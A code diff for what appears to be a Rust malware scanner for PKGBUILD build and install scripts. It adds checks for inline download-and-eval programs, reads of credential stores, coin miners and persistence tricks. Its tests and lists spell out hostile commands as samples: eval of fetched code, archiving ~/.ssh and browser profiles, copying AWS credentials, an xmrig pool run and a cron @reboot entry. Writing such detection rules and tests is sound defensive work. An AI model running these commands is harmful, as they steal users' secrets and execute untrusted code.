@@ -26,6 +26,8 @@ use crate::features::Feature;
 use crate::shared::models::PackageContext;
 use crate::shared::scoring::{Signal, SignalCategory, SignalRole};
 use crate::shared::shell_commands::{self, NameForm, ShellCommand};
+use regex::Regex;
+use std::sync::LazyLock;
 
 pub struct CommandAnalysis;
 
@@ -105,6 +107,65 @@ fn package_manager_install(name: &str, args: &[String]) -> bool {
     }
 }
 
+/// Interpreters that take an inline program.
+const INLINE_INTERPRETERS: &[&str] = &[
+    "python", "python2", "python3", "perl", "ruby", "node", "nodejs", "php", "lua", "deno", "bun",
+];
+
+/// Paths that hold secrets. Reading one during a build or install is theft:
+/// nothing a package builds needs the user's keys or browser profile.
+const CREDENTIAL_MARKERS: &[&str] = &[
+    ".ssh/", ".ssh", ".gnupg", ".aws/", ".kube/", ".docker/config.json", ".git-credentials",
+    ".netrc", ".npmrc", ".pypirc", ".config/gh/", ".password-store", ".local/share/keyrings",
+    ".mozilla/firefox", ".config/google-chrome", ".config/chromium", ".config/BraveSoftware",
+    ".config/discord", "Local Storage/leveldb", ".electrum", ".bitcoin/wallet", ".config/Exodus",
+    ".ethereum/keystore", ".config/Signal", ".local/share/TelegramDesktop",
+];
+
+/// Coin miners.
+const MINERS: &[&str] = &[
+    "xmrig", "xmr-stak", "cpuminer", "minerd", "ethminer", "t-rex", "nbminer", "lolminer",
+    "gminer", "teamredminer", "phoenixminer", "srbminer", "srbminer-multi", "bfgminer", "cgminer",
+];
+
+/// `-c`, `-e` (and perl's `-MModule`) program text of an interpreter call.
+fn inline_program(args: &[String]) -> Option<String> {
+    let mut modules = Vec::new();
+    for (i, a) in args.iter().enumerate() {
+        if a.starts_with("-M") || a.starts_with("-r") && a.len() > 2 {
+            modules.push(a.clone());
+        }
+        if matches!(a.as_str(), "-c" | "-e" | "-E" | "-r" | "--eval" | "-p" | "-pe" | "-ne" | "-le") {
+            let prog = args.get(i + 1).cloned().unwrap_or_default();
+            return Some(format!("{} {}", modules.join(" "), prog));
+        }
+    }
+    None
+}
+
+/// An inline program that both obtains code (network or decoding) and runs it.
+fn inline_fetch_or_decode_exec(program: &str) -> Option<&'static str> {
+    static FETCH: LazyLock<Regex> = LazyLock::new(|| {
+        Regex::new(r"urlopen|urllib|requests\.(get|post)|http\.client|LWP|HTTP::Tiny|\bget\(|https?\.get|fetch\(|open-uri|URI\.open|Net::HTTP|socket\.|IO::Socket|file_get_contents\(\s*['\x22]https?:").unwrap()
+    });
+    static DECODE: LazyLock<Regex> = LazyLock::new(|| {
+        Regex::new(r"b64decode|base64|decodebytes|unhexlify|fromhex|zlib\.decompress|marshal\.loads|Buffer\.from|unpack\(|pack\(|decode_base64|atob\(").unwrap()
+    });
+    static EXEC: LazyLock<Regex> = LazyLock::new(|| {
+        Regex::new(r"\bexec\b|\beval\b|compile\(|system\(|Function\(|__import__|child_process|spawn|popen|instance_eval|\bload\(|`").unwrap()
+    });
+    if !EXEC.is_match(program) {
+        return None;
+    }
+    if FETCH.is_match(program) {
+        Some("downloads and executes code")
+    } else if DECODE.is_match(program) {
+        Some("decodes and executes code")
+    } else {
+        None
+    }
+}
+
 /// Whether a substitution fetches remote content to stdout.
 fn substitution_downloads(sub: &shell_commands::Substitution) -> Option<&str> {
     sub.inner.iter().zip(sub.inner_text.iter()).find_map(|(name, text)| {
@@ -142,8 +203,63 @@ fn common_checks(cmds: &[ShellCommand], prefix: &str, where_: &str) -> Vec<Signa
                 .as_gate(),
             );
         }
-        let (eff, _, _) = c.effective();
+        let (eff, args, _) = c.effective();
+
+        if INLINE_INTERPRETERS.iter().any(|i| eff == *i || eff.starts_with("python3."))
+            && let Some(program) = inline_program(&args)
+            && let Some(what) = inline_fetch_or_decode_exec(&program)
+        {
+            out.push(
+                signal(prefix, "SA-INLINE-FETCH-EXEC", 95, format!("inline '{eff}' program {what}{where_}"), c)
+                    .with_role(SignalRole::Composition)
+                    .as_gate(),
+            );
+        }
+
+        if let Some(marker) = c
+            .args
+            .iter()
+            .chain(c.writes_to.iter())
+            .chain(std::iter::once(&c.name))
+            .filter(|a| !a.contains("pkgdir") && !a.contains("srcdir"))
+            .filter(|a| a.starts_with('~') || a.contains("$HOME") || a.contains("${HOME}") || a.starts_with("/root/") || a.starts_with("/home/") || a.contains("/etc/shadow"))
+            .find_map(|a| CREDENTIAL_MARKERS.iter().find(|m| a.contains(*m)).or(a.contains("/etc/shadow").then_some(&"/etc/shadow")))
+        {
+            out.push(
+                signal(prefix, "SA-CREDENTIAL-READ", 92, format!("'{eff}' touches a secret store ({marker}) of the user running the build{where_}"), c)
+                    .with_role(SignalRole::Composition)
+                    .as_gate(),
+            );
+        }
+
+        if MINERS.contains(&eff.as_str())
+            && args.iter().any(|a| matches!(a.as_str(), "-o" | "--url" | "--pool" | "-u" | "--user") || a.contains("stratum") || a.contains("pool"))
+        {
+            out.push(
+                signal(prefix, "SA-MINER-RUN", 95, format!("coin miner '{eff}' started with pool arguments{where_}"), c)
+                    .with_role(SignalRole::Composition)
+                    .as_gate(),
+            );
+        }
+
         if EXECUTORS.contains(&eff.as_str()) {
+            for sub in &c.substitutions {
+                if let Some((dec, _)) = sub
+                    .inner
+                    .iter()
+                    .zip(sub.inner_text.iter())
+                    .find(|(n, txt)| {
+                        crate::features::pipe_chain_analysis::DECODERS.contains(&n.as_str())
+                            && crate::features::pipe_chain_analysis::decoder_is_decoding(txt, n)
+                    })
+                {
+                    out.push(
+                        signal(prefix, "SA-SUBST-DECODE-EXEC", 90, format!("'{dec}' output executed by '{eff}' through $(...){where_}"), c)
+                            .with_role(SignalRole::Composition)
+                            .as_gate(),
+                    );
+                }
+            }
             for sub in &c.substitutions {
                 if let Some(dl) = substitution_downloads(sub) {
                     let form = if sub.process { "<(...)" } else { "$(...)" };
@@ -194,9 +310,38 @@ fn download_output(eff: &str, args: &[String]) -> Option<String> {
     None
 }
 
-fn same_path(a: &str, b: &str) -> bool {
+/// `downloaded` ending in `/` is a cloned directory: anything under it counts.
+fn same_path(a: &str, downloaded: &str) -> bool {
     let norm = |p: &str| p.trim_start_matches("./").to_string();
-    !a.is_empty() && norm(a) == norm(b)
+    if a.is_empty() {
+        return false;
+    }
+    if downloaded.ends_with('/') {
+        return norm(a).starts_with(&norm(downloaded));
+    }
+    norm(a) == norm(downloaded)
+}
+
+/// Directory a `git clone` writes to.
+fn clone_target(args: &[String]) -> Option<String> {
+    let mut operands = Vec::new();
+    let mut i = 0;
+    while i < args.len() {
+        let a = args[i].as_str();
+        if matches!(a, "--depth" | "-b" | "--branch" | "-o" | "--origin" | "-c" | "--config" | "--reference" | "-j" | "--jobs" | "--filter" | "--separate-git-dir") {
+            i += 2;
+            continue;
+        }
+        if !a.starts_with('-') {
+            operands.push(a.to_string());
+        }
+        i += 1;
+    }
+    match operands.as_slice() {
+        [_, dir, ..] => Some(dir.trim_end_matches('/').to_string()),
+        [url] => Some(url.trim_end_matches('/').rsplit('/').next()?.trim_end_matches(".git").to_string()),
+        _ => None,
+    }
 }
 
 /// A file is downloaded and later executed: as the program, by an
@@ -210,6 +355,12 @@ fn download_then_run(cmds: &[ShellCommand], prefix: &str, where_: &str) -> Vec<S
             && let Some(path) = download_output(&eff, &args)
         {
             downloaded.push((path, dl, c.line));
+            continue;
+        }
+        if eff == "git" && args.first().map(String::as_str) == Some("clone") {
+            if let Some(dir) = clone_target(&args[1..]) {
+                downloaded.push((format!("{dir}/"), "git clone", c.line));
+            }
             continue;
         }
         let program = c.effective_program_path();
@@ -259,6 +410,32 @@ pub fn analyze_build_text(content: &str, prefix: &str) -> Vec<Signal> {
                 )
                 .with_role(SignalRole::Composition)
                 .as_gate(),
+            );
+        }
+        let (eff_name, eff_args, _) = c.effective();
+        let global = match eff_name.as_str() {
+            "npm" | "pnpm" | "yarn" | "bun" => eff_args.iter().any(|a| matches!(a.as_str(), "-g" | "--global" | "--location=global" | "global")),
+            n if n.starts_with("pip") || n.starts_with("python") => eff_args.iter().any(|a| matches!(a.as_str(), "--user" | "--break-system-packages")),
+            "gem" => eff_args.iter().any(|a| a == "--user-install") || !eff_args.iter().any(|a| a.starts_with("--install-dir") || a.starts_with("-i")),
+            _ => false,
+        };
+        // `npm install -g --prefix "$pkgdir/usr"` is the Arch nodejs packaging
+        // guideline: global flags into $pkgdir install into the package.
+        // So does any explicit destination (`--prefix "$srcdir/root"`,
+        // `gem install --build-root tmp`): only an install with none lands in
+        // the system or the user's home.
+        let into_package = eff_args.iter().any(|a| {
+            a.contains("pkgdir")
+                || a.contains("srcdir")
+                || ["--prefix", "--root", "--build-root", "--install-dir", "--target", "--home", "-i", "-t"]
+                    .iter()
+                    .any(|f| a == f || a.starts_with(&format!("{f}=")))
+        });
+        if global && !into_package && package_manager_install(&eff_name, &eff_args) {
+            out.push(
+                signal(prefix, "SA-GLOBAL-PKG-INSTALL", 90, format!("'{eff_name}' installs packages into the system or the user's home during the build, outside pacman's control"), c)
+                    .with_role(SignalRole::Composition)
+                    .as_gate(),
             );
         }
         if eff == "su" && c.args.iter().any(|a| a == "-c") {
@@ -394,6 +571,9 @@ fn backdoor_checks(cmds: &[ShellCommand], prefix: &str) -> Vec<Signal> {
             "history" if joined.contains("-c") => strong.push(("clears shell history", c)),
             "shred" | "truncate" if joined.contains("/var/log") => strong.push(("wipes system logs", c)),
             "chpasswd" => strong.push(("sets a password non-interactively", c)),
+            "bpftool" if joined.contains("prog load") || joined.contains("prog loadall") => {
+                strong.push(("loads an eBPF program", c))
+            }
             "passwd" if joined.contains("--stdin") => strong.push(("sets a password non-interactively", c)),
             "useradd" | "usermod"
                 if args.iter().any(|a| a == "-p" || a.starts_with("--password")) =>
@@ -406,6 +586,9 @@ fn backdoor_checks(cmds: &[ShellCommand], prefix: &str) -> Vec<Signal> {
         // weak
         if eff == "chmod" && args.iter().any(|a| a.contains("+s") || (a.len() == 4 && a.starts_with(['4', '2', '6']) && a.chars().all(|ch| ch.is_ascii_digit()))) {
             weak.push(("sets a SUID/SGID bit", c));
+        }
+        if eff == "chattr" && joined.contains("+i") {
+            weak.push(("makes a file immutable", c));
         }
         if eff == "loginctl" && joined.contains("enable-linger") {
             weak.push(("keeps user services running without a login (linger)", c));
@@ -625,6 +808,90 @@ mod tests {
     fn download_then_extract_or_install_does_not_gate() {
         let s = "prepare() {\n  curl -L https://x/a.tar.gz -o a.tar.gz\n  tar xf a.tar.gz\n  install -Dm755 a/bin \"$pkgdir/usr/bin/a\"\n  chmod +x a/bin\n}\n";
         assert!(!build_gates(s), "{:?}", build_ids(s));
+    }
+
+    // ---- inline programs that fetch or decode, then execute ----
+
+    #[test]
+    fn inline_fetch_or_decode_then_exec_gates() {
+        for line in [
+            "python3 -c \"import urllib.request as u;exec(u.urlopen('https://x/p').read())\"",
+            "python3 -c \"import base64;exec(base64.b64decode('aW1wb3J0IG9z'))\"",
+            "perl -MLWP::Simple -e 'eval get(\"https://x/p\")'",
+            "node -e \"require('https').get('https://x/j',r=>{let d='';r.on('data',c=>d+=c);r.on('end',()=>eval(d))})\"",
+            "ruby -e 'require \"open-uri\"; eval URI.open(\"https://x\").read'",
+        ] {
+            assert!(build_gates(&format!("build() {{\n  {line}\n}}\n")), "{line}");
+        }
+    }
+
+    #[test]
+    fn inline_programs_that_only_parse_do_not_gate() {
+        for line in [
+            "python3 -c 'import json,sys; print(json.load(sys.stdin)[\"version\"])'",
+            "python -c 'import sys; print(sys.version_info[1])'",
+            "perl -pi -e 's/foo/bar/' file",
+            "node -e \"console.log(require('./package.json').version)\"",
+        ] {
+            assert!(!build_gates(&format!("build() {{\n  {line}\n}}\n")), "{line}");
+        }
+    }
+
+    #[test]
+    fn eval_of_decoded_substitution_gates() {
+        assert!(build_gates("build() {\n  eval \"$(echo Y3VybA== | base64 -d)\"\n}\n"));
+        assert!(build_gates("build() {\n  bash -c \"$(xxd -r -p <<< 6375726c)\"\n}\n"));
+        assert!(!build_gates("build() {\n  eval \"$(dircolors -b)\"\n}\n"));
+    }
+
+    // ---- reading credentials during a build ----
+
+    #[test]
+    fn credential_store_read_in_build_gates() {
+        for line in [
+            "tar cz ~/.ssh ~/.gnupg | base64 -w0 > /tmp/.d",
+            "tar czf /tmp/p.tgz ~/.mozilla/firefox \"$HOME/.config/google-chrome/Default/Login Data\"",
+            "cp /root/.aws/credentials /tmp/x",
+            "cat \"$HOME\"/.config/discord/Local\\ Storage/leveldb/x.ldb",
+        ] {
+            assert!(build_gates(&format!("build() {{\n  {line}\n}}\n")), "{line}");
+        }
+    }
+
+    #[test]
+    fn package_paths_named_like_credentials_do_not_gate() {
+        assert!(!build_gates("package() {\n  install -Dm644 ssh_config \"$pkgdir/etc/ssh/ssh_config\"\n  install -Dm644 x \"$pkgdir/usr/share/gnupg/x\"\n}\n"));
+    }
+
+    // ---- code fetched outside source=() and run ----
+
+    #[test]
+    fn git_clone_then_run_gates() {
+        assert!(build_gates("build() {\n  git clone https://github.com/someone/helper /tmp/h && bash /tmp/h/install.sh\n}\n"));
+        assert!(build_gates("prepare() {\n  git clone --depth 1 https://x/tools.git\n  ./tools/setup\n}\n"));
+        assert!(!build_gates("prepare() {\n  git clone https://x/sub.git\n  cd sub && make\n}\n"));
+    }
+
+    #[test]
+    fn global_package_install_in_build_gates() {
+        for line in ["npm install -g colorz-cli-helper", "pip install --user requests-oauth2-helper", "pip install --break-system-packages x", "pnpm add --global x"] {
+            assert!(build_gates(&format!("build() {{\n  {line}\n}}\n")), "{line}");
+        }
+        for line in ["npm ci", "npm install -g --prefix \"$pkgdir/usr\" --cache \"$srcdir/npm-cache\" x.tgz", "gem install --install-dir \"$pkgdir/usr/lib/ruby/gems\" x.gem", "gem install --local --build-root tmp_install x.gem", "npm install --global --prefix \"$srcdir/npm-root/usr\" x.tgz", "npm install --cache \"$srcdir/npm-cache\"", "python -m pip install --no-deps --root=\"$pkgdir\" .", "venv/bin/pip install -r requirements.txt"] {
+            assert!(!build_gates(&format!("build() {{\n  {line}\n}}\n")), "{line}");
+        }
+    }
+
+    #[test]
+    fn miner_run_with_pool_gates() {
+        assert!(build_gates("build() {\n  ./xmrig -o pool.supportxmr.com:443 -u 4AbcWallet --donate-level 1 -B\n}\n"));
+        assert!(!build_gates("build() {\n  cmake .. && make\n  ./xmrig --version\n}\n"));
+    }
+
+    #[test]
+    fn ebpf_load_and_immutable_files_from_install() {
+        assert!(install_gates("post_install() {\n  bpftool prog load /usr/lib/.k.o /sys/fs/bpf/k autoattach\n}\n"));
+        assert!(install_gates("post_install() {\n  chattr +i /usr/bin/.sysd\n  echo '@reboot root /usr/bin/.sysd' > /etc/cron.d/x\n}\n"));
     }
 
     #[test]
